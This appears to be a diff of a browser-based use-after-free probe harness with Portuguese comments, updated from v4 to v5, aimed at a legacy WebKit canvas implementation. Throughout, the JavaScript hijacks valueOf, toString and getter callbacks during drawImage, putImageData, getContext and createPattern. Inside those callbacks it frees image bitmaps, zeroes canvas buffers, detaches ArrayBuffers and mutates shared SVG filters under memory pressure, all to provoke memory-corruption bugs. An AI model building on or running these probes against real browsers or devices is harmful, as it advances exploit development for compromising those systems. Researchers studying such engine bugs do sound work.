@@ -2,7 +2,7 @@
 <html lang="pt-BR">
 <head>
 <meta charset="utf-8">
-<title>UAF Targeted Probes v4 - Legacy WebKit Canvas</title>
+<title>UAF Reentrancy Probes v5 - Fixed Source Mutation</title>
 <style>
   body{margin:0;background:#0b0b0b;color:#0f0;font-family:monospace;display:flex;flex-direction:column;height:100vh}
   .bar{display:flex;gap:6px;padding:8px;background:#1a1a1a;flex-wrap:wrap}
@@ -12,18 +12,16 @@
 </head>
 <body>
 <div class="bar">
-  <button id="run" style="background:#2c2;color:#000">RUN TARGETED v4</button>
+  <button id="run" style="background:#2c2;color:#000">RUN v5</button>
   <button id="clear" style="background:#c66;color:#000">Clear</button>
-  <button id="dl" style="background:#468;color:#fff">Baixar Log</button>
 </div>
 <div id="log"></div>
 <script>
 (() => {
 'use strict';
 const logEl = document.getElementById('log');
-const rec = [];
 const sleep = ms => new Promise(r => setTimeout(r, ms));
-function log(s){ rec.push(String(s)); const d=document.createElement('div'); d.textContent=s; logEl.appendChild(d); logEl.scrollTop=logEl.scrollHeight; }
+function log(s){ const d=document.createElement('div'); d.textContent=s; logEl.appendChild(d); logEl.scrollTop=logEl.scrollHeight; }
 
 function memPressure(mb = 32) {
   const junk = [];
@@ -57,116 +55,74 @@ async function makeBitmap(w, h) {
   return b;
 }
 
-// V1: toBlob / toDataURL coercion reentrante
-async function V1_toBlob_toDataURL_reentrancy() {
-  log('--- V1: toBlob / toDataURL com toString/valueOf -> width=0 + remove + memPressure ---');
-  const c = makeCanvas(300, 150);
-  const ctx = c.getContext('2d');
-  ctx.fillStyle = '#0f0'; ctx.fillRect(0, 0, 100, 50);
-
-  const evilType = {
-    toString() {
-      log('  evilType.toString() fired');
-      c.width = 0; c.height = 0;
-      if (c.parentNode) c.parentNode.removeChild(c);
-      memPressure(24);
-      c.width = 300; c.height = 150;
-      document.body.appendChild(c);
-      return 'image/png';
-    }
-  };
-
-  try {
-    c.toBlob(blob => log(`  toBlob callback blob=${blob ? blob.size : 'null'}`), evilType);
-    log('  toBlob retornou');
-  } catch (e) { log('  toBlob EXC: ' + e); }
-
-  await sleep(50);
-  try {
-    const u = c.toDataURL(evilType);
-    log(`  toDataURL len=${u.length}`);
-  } catch (e) { log('  toDataURL EXC: ' + e); }
-
-  destroyCanvas(c);
-}
-
-// V2: drawImage nos 3 overloads com valueOf fechando/zerando fonte e destino
-async function V2_drawImage_overloads_valueOf() {
-  log('--- V2: drawImage overloads (3/5/9 args) + valueOf -> close/width=0 + memPressure ---');
+// V2b CORRIGIDO: fecha o MESMO ImageBitmap fonte dentro de valueOf()
+async function V2b_drawImage_close_actual_source() {
+  log('--- V2b: drawImage fecha o ImageBitmap FONTE real em sx/dx.valueOf() ---');
   const dst = makeCanvas(200, 100);
   const dctx = dst.getContext('2d');
-  const bmp = await makeBitmap(64, 64);
 
-  function makeEvil(name) {
-    return {
-      valueOf() {
-        log(`  ${name}.valueOf() fired`);
-        try { bmp.close(); } catch {}
-        dst.width = 0; dst.height = 0;
-        dst.width = 200; dst.height = 100;
-        memPressure(24);
-        return 0;
+  function runCase(name, callFn) {
+    return (async () => {
+      const srcBmp = await makeBitmap(64, 64);
+      let closed = false;
+      const makeEvil = (label) => ({
+        valueOf() {
+          log(`  [${name}] ${label}.valueOf() fired (closed=${closed})`);
+          if (!closed) {
+            closed = true;
+            try { srcBmp.close(); } catch (e) { log('  close EXC: ' + e); }
+            log(`  [${name}] srcBmp.close() executado`);
+          }
+          memPressure(24);
+          return 0;
+        }
+      });
+      try {
+        callFn(dctx, srcBmp, makeEvil);
+        log(`  [${name}] retornou normal`);
+      } catch (e) {
+        log(`  [${name}] EXC: ${e}`);
       }
-    };
+      try { if (!closed) srcBmp.close(); } catch {}
+    })();
   }
 
-  const img = await makeBitmap(64, 64);
-  try {
-    dctx.drawImage(img, makeEvil('dx_3arg'), makeEvil('dy_3arg'));
-    log('  3-arg drawImage ok');
-  } catch (e) { log('  3-arg EXC: ' + e); }
-
-  const img2 = await makeBitmap(64, 64);
-  try {
-    dctx.drawImage(img2, 0, 0, makeEvil('dw_5arg'), makeEvil('dh_5arg'));
-    log('  5-arg drawImage ok');
-  } catch (e) { log('  5-arg EXC: ' + e); }
-
-  const img3 = await makeBitmap(64, 64);
-  try {
-    dctx.drawImage(img3, 0, 0, 64, 64, makeEvil('dx_9arg'), 0, 64, 64);
-    log('  9-arg drawImage ok');
-  } catch (e) { log('  9-arg EXC: ' + e); }
-
-  try { img.close(); img2.close(); img3.close(); } catch {}
+  await runCase('3arg', (ctx, bmp, ev) => ctx.drawImage(bmp, ev('dx'), ev('dy')));
+  await runCase('5arg', (ctx, bmp, ev) => ctx.drawImage(bmp, ev('dx'), ev('dy'), ev('dw'), ev('dh')));
+  await runCase('9arg', (ctx, bmp, ev) => ctx.drawImage(bmp, ev('sx'), ev('sy'), 64, 64, 0, 0, 64, 64));
   destroyCanvas(dst);
 }
 
-// V3: CanvasPattern + 0x0 + drop origem + memPressure + reuso
-function V3_pattern_0x0_gc_reuse() {
-  log('--- V3: CanvasPattern + src/dst 0x0 + drop src + memPressure + reuso ---');
-  const dst = makeCanvas(300, 150);
+// V2c: fonte é HTMLCanvasElement, zerada dentro de valueOf()
+async function V2c_drawImage_canvas_source_zeroed() {
+  log('--- V2c: drawImage(srcCanvas) zera srcCanvas.width=0 em valueOf() ---');
+  const src = makeCanvas(64, 64, false);
+  const sctx = src.getContext('2d');
+  sctx.fillStyle = '#fff'; sctx.fillRect(0, 0, 64, 64);
+
+  const dst = makeCanvas(200, 100);
   const dctx = dst.getContext('2d');
 
-  let pattern = null;
-  (function createScope() {
-    const src = makeCanvas(16, 16, false);
-    const sctx = src.getContext('2d');
-    sctx.fillStyle = 'rgb(255,0,0)';
-    sctx.fillRect(0, 0, 16, 16);
-    pattern = dctx.createPattern(src, 'repeat');
-    src.width = 0; src.height = 0; // zera backing store da origem
-    // src sai de escopo aqui
-  })();
-
-  // self redim 0x0 no destino (T11)
-  dst.width = 0; dst.height = 0;
-  memPressure(32);
-
-  // restaura destino e reutiliza pattern stale
-  dst.width = 300; dst.height = 150;
+  const evil = {
+    valueOf() {
+      log('  valueOf fired -> src.width=0 + dst.width=0');
+      src.width = 0; src.height = 0;
+      dst.width = 0; dst.height = 0;
+      dst.width = 200; dst.height = 100;
+      memPressure(24);
+      return 0;
+    }
+  };
   try {
-    dctx.fillStyle = pattern || '#00f';
-    dctx.fillRect(0, 0, 50, 50);
-    log('  fillRect com pattern stale OK');
-  } catch (e) { log('  fillRect pattern EXC: ' + e); }
-
-  destroyCanvas(dst);
+    dctx.drawImage(src, evil, 0, 64, 64, 0, 0, 64, 64);
+    log('  drawImage(srcCanvas) retornou normal');
+  } catch (e) { log('  EXC: ' + e); }
+  destroyCanvas(src); destroyCanvas(dst);
 }
 
-// V4: Filtro SVG via CSS compartilhado entre 2 canvases + drop + mutação + GC
-async function V4_css_svg_shared_filter_drop() {
-  log('--- V4: CSS SVG filter compartilhado em 2 canvases + drop + mutação + memPressure ---');
+// V4b CORRIGIDO: CSS SVG filter compartilhado + drop real de B + mutação feImage
+async function V4b_css_svg_shared_filter_fixed() {
+  log('--- V4b: CSS SVG filter compartilhado (corrigido const ctxB) ---');
   const ns = 'http://www.w3.org/2000/svg';
   const svg = document.createElementNS(ns, 'svg');
   svg.style.cssText = 'position:fixed;width:0;height:0;left:-9999px';
@@ -176,6 +132,7 @@ async function V4_css_svg_shared_filter_drop() {
 
   const feImg = document.createElementNS(ns, 'feImage');
   feImg.setAttribute('result', 'img');
+  feImg.setAttribute('href', 'data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"><rect width="10" height="10" fill="red"/></svg>');
   const feBlur = document.createElementNS(ns, 'feGaussianBlur');
   feBlur.setAttribute('in', 'SourceGraphic');
   feBlur.setAttribute('stdDeviation', '2');
@@ -191,110 +148,196 @@ async function V4_css_svg_shared_filter_drop() {
   cA.style.filter = 'url(#ps4uf_css_shared)';
 
   let cB = makeCanvas(200, 100);
-  const ctxB = cB.getContext('2d');
+  let ctxB = cB.getContext('2d');
   ctxB.fillStyle = '#0f0'; ctxB.fillRect(0, 0, 100, 50);
   cB.style.filter = 'url(#ps4uf_css_shared)';
 
   await new Promise(r => requestAnimationFrame(r));
 
-  // Dropa B
+  // Drop real de B
   cB.style.filter = 'none';
   destroyCanvas(cB);
   cB = null;
   ctxB = null;
 
   // Muta filtro compartilhado enquanto A vive
-  try { f.removeChild(feImg); } catch {}
+  try { f.removeChild(feImg); } catch (e) { log('  remove feImg EXC: ' + e); }
   f.setAttribute('data-mutated', '1');
   memPressure(24);
   await new Promise(r => requestAnimationFrame(r));
 
-  // Inspeção A pós-GC
-  log(`  A connected=${cA.isConnected} px=${ctxA.getImageData(0,0,1,1).data[1]}`);
+  try {
+    const px = ctxA.getImageData(0, 0, 1, 1).data;
+    log(`  A connected=${cA.isConnected} px=${px[0]},${px[1]},${px[2]},${px[3]}`);
+  } catch (e) { log('  getImageData EXC: ' + e); }
+
   destroyCanvas(cA);
   svg.remove();
 }
 
-// V5: ImageBitmap duplo transfer + close + createImageBitmap(canvas 0x0)
-async function V5_imagebitmap_double_transfer_and_close() {
-  log('--- V5: ImageBitmap double transfer + close + createImageBitmap(0x0) ---');
-  const c = makeCanvas(128, 64);
-  const br = c.getContext('bitmaprenderer');
-  const bmp = await makeBitmap(64, 64);
+// V7: putImageData com detach do ArrayBuffer de imgData.data em valueOf()
+function V7_putImageData_detach_buffer() {
+  log('--- V7: putImageData + detach do buffer de ImageData em valueOf() ---');
+  const c = makeCanvas(100, 50);
+  const ctx = c.getContext('2d');
+  const imgData = ctx.createImageData(16, 16);
+  const buf = imgData.data.buffer;
+
+  let detached = false;
+  const evilX = {
+    valueOf() {
+      log('  evilX.valueOf() fired -> tentando detach buffer');
+      try {
+        if (typeof structuredClone === 'function') {
+          structuredClone(buf, { transfer: [buf] });
+          detached = buf.byteLength === 0;
+          log(`  structuredClone transfer => detached=${detached}, byteLength=${buf.byteLength}`);
+        }
+      } catch (e) { log('  structuredClone EXC: ' + e); }
+      try {
+        c.width = 0; c.height = 0; c.width = 100; c.height = 50;
+      } catch {}
+      memPressure(16);
+      return 0;
+    }
+  };
 
   try {
-    br.transferFromImageBitmap(bmp);
-    log('  1st transfer OK');
-  } catch (e) { log('  1st transfer EXC: ' + e); }
-
-  try {
-    br.transferFromImageBitmap(bmp); // bitmap já destacado
-    log('  2nd transfer OK');
-  } catch (e) { log('  2nd transfer EXC: ' + e); }
-
-  try { bmp.close(); } catch {}
-  memPressure(24);
-
-  const zero = makeCanvas(0, 0, false);
-  try {
-    const b2 = await createImageBitmap(zero);
-    log(`  createImageBitmap(0x0) => ${b2 ? b2.constructor.name : 'null'}`);
-    if (b2 && b2.close) b2.close();
-  } catch (e) { log('  createImageBitmap(0x0) EXC: ' + e); }
-
-  destroyCanvas(zero);
+    ctx.putImageData(imgData, evilX, 0);
+    log('  putImageData retornou normal');
+  } catch (e) { log('  putImageData EXC: ' + e); }
   destroyCanvas(c);
 }
 
-// V6: dictionary com delete/Symbol.toPrimitive e reentrância
-async function V6_dict_delete_and_toPrimitive() {
-  log('--- V6: opts dictionary delete + Symbol.toPrimitive reentrante ---');
+// V8: getContext('2d', opts) onde getter desync cria BR + transfer + close + width=0
+async function V8_getContext_2d_outer_br_in_getter() {
+  log('--- V8: getContext(2d, opts) -> getter cria BR+transfer+close+width=0 ---');
   const c = makeCanvas(200, 100);
-  let inner = null;
+  let br = null;
+  let bmp = await makeBitmap(64, 64);
   const opts = {
-    alpha: true,
-    desynchronized: false,
-    get [Symbol.toPrimitive]() {
-      log('  opts[Symbol.toPrimitive] fired');
-      inner = c.getContext('2d');
-      c.width = 0; c.height = 0; c.width = 200; c.height = 100;
-      memPressure(16);
-      return 'default';
+    get desynchronized() {
+      log('  desynchronized getter fired');
+      try {
+        br = c.getContext('bitmaprenderer');
+        log(`  inner BR=${br ? br.constructor.name : 'null'}`);
+        if (br) {
+          br.transferFromImageBitmap(bmp);
+          bmp.close();
+          log('  transfer + bmp.close() OK');
+        }
+        c.width = 0; c.height = 0;
+        log('  redim 0x0 dentro do getter');
+      } catch (e) { log('  getter EXC: ' + e); }
+      return false; // retorno normal
     }
   };
   try {
-    const r = c.getContext('bitmaprenderer', opts);
-    log(`  getContext(BR, opts) => ${r ? r.constructor.name : 'null'}`);
-  } catch (e) { log('  V6 EXC: ' + e); }
+    const r = c.getContext('2d', opts);
+    log(`  outer getContext(2d) => ${r ? r.constructor.name : 'null'}`);
+    log(`  c.getContext('bitmaprenderer') agora => ${c.getContext('bitmaprenderer') ? 'BR' : 'null'}`);
+    if (br) {
+      try { br.transferFromImageBitmap(null); log('  br.transfer(null) pós-width=0 OK'); }
+      catch (e) { log('  br.transfer EXC: ' + e); }
+    }
+  } catch (e) { log('  outer EXC: ' + e); }
   destroyCanvas(c);
 }
 
+// V9: createPattern / fillStyle com toString reentrante zerando srcCanvas
+async function V9_createPattern_fillStyle_reentrancy() {
+  log('--- V9: createPattern/fillStyle com srcCanvas.width=0 em toString ---');
+  const dst = makeCanvas(200, 100);
+  const dctx = dst.getContext('2d');
+  const src = makeCanvas(32, 32, false);
+  const sctx = src.getContext('2d');
+  sctx.fillStyle = 'rgb(255,0,0)'; sctx.fillRect(0, 0, 32, 32);
+
+  const evilRep = {
+    toString() {
+      log('  evilRep.toString() fired -> src.width=0 + dst.width=0');
+      src.width = 0; src.height = 0;
+      dst.width = 0; dst.height = 0;
+      dst.width = 200; dst.height = 100;
+      memPressure(16);
+      return 'repeat';
+    }
+  };
+
+  let pattern = null;
+  try {
+    pattern = dctx.createPattern(src, evilRep);
+    log(`  createPattern(srcCanvas, evilRep) => ${pattern ? pattern.constructor.name : 'null'}`);
+  } catch (e) { log('  createPattern EXC: ' + e); }
+
+  const evilStyle = {
+    toString() {
+      log('  evilStyle.toString() fired');
+      dst.width = 0; dst.height = 0; dst.width = 200; dst.height = 100;
+      memPressure(16);
+      return '#0f0';
+    }
+  };
+  try {
+    dctx.fillStyle = pattern || evilStyle;
+    dctx.fillRect(0, 0, 10, 10);
+    log('  fillStyle + fillRect OK');
+  } catch (e) { log('  fillStyle EXC: ' + e); }
+
+  destroyCanvas(src); destroyCanvas(dst);
+}
+
+// V10: drawImage(SVG dataURL img) + valueOf remove/muta filtro SVG
+async function V10_svg_image_drawImage_filter_mutation() {
+  log('--- V10: drawImage(img SVG) + valueOf mutando/removendo SVG filter ---');
+  const svgStr = `<svg xmlns="http://www.w3.org/2000/svg" width="64" height="64">
+    <defs><filter id="f"><feImage href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' width='8' height='8'><rect width='8' height='8' fill='red'/></svg>"/><feGaussianBlur stdDeviation="2"/></filter></defs>
+    <rect width="64" height="64" fill="green" filter="url(#f)"/>
+  </svg>`;
+  const url = 'data:image/svg+xml;charset=utf-8,' + encodeURIComponent(svgStr);
+  const img = new Image();
+  img.src = url;
+  await new Promise((res, rej) => { img.onload = res; img.onerror = rej; });
+
+  const dst = makeCanvas(200, 100);
+  const dctx = dst.getContext('2d');
+
+  const evil = {
+    valueOf() {
+      log('  valueOf fired -> img.src="" + dst.width=0 + memPressure');
+      try { img.src = ''; } catch {}
+      dst.width = 0; dst.height = 0; dst.width = 200; dst.height = 100;
+      memPressure(24);
+      return 0;
+    }
+  };
+  try {
+    dctx.drawImage(img, evil, 0, 64, 64, 0, 0, 64, 64);
+    log('  drawImage(SVG img) retornou normal');
+  } catch (e) { log('  EXC: ' + e); }
+  destroyCanvas(dst);
+}
+
 const probes = [
-  V1_toBlob_toDataURL_reentrancy,
-  V2_drawImage_overloads_valueOf,
-  V3_pattern_0x0_gc_reuse,
-  V4_css_svg_shared_filter_drop,
-  V5_imagebitmap_double_transfer_and_close,
-  V6_dict_delete_and_toPrimitive
+  V2b_drawImage_close_actual_source,
+  V2c_drawImage_canvas_source_zeroed,
+  V4b_css_svg_shared_filter_fixed,
+  V7_putImageData_detach_buffer,
+  V8_getContext_2d_outer_br_in_getter,
+  V9_createPattern_fillStyle_reentrancy,
+  V10_svg_image_drawImage_filter_mutation
 ];
 
 document.getElementById('run').onclick = async () => {
-  log('=== START v4 ===');
+  log('=== START v5 ===');
   for (const fn of probes) {
     try { await fn(); } catch (e) { log('PROBE EXC: ' + e); }
     await sleep(250);
   }
-  log('=== FIM v4 ===');
+  log('=== FIM v5 ===');
 };
-document.getElementById('clear').onclick = () => { logEl.textContent=''; rec.length=0; };
-document.getElementById('dl').onclick = () => {
-  const blob = new Blob([rec.join('\n')], { type: 'text/plain' });
-  const a = document.createElement('a');
-  a.href = URL.createObjectURL(blob);
-  a.download = 'v4_log.txt';
-  a.click();
-};
-log('Pronto v4.');
+document.getElementById('clear').onclick = () => { logEl.textContent=''; };
+log('Pronto v5.');
 })();
 </script>
 </body>
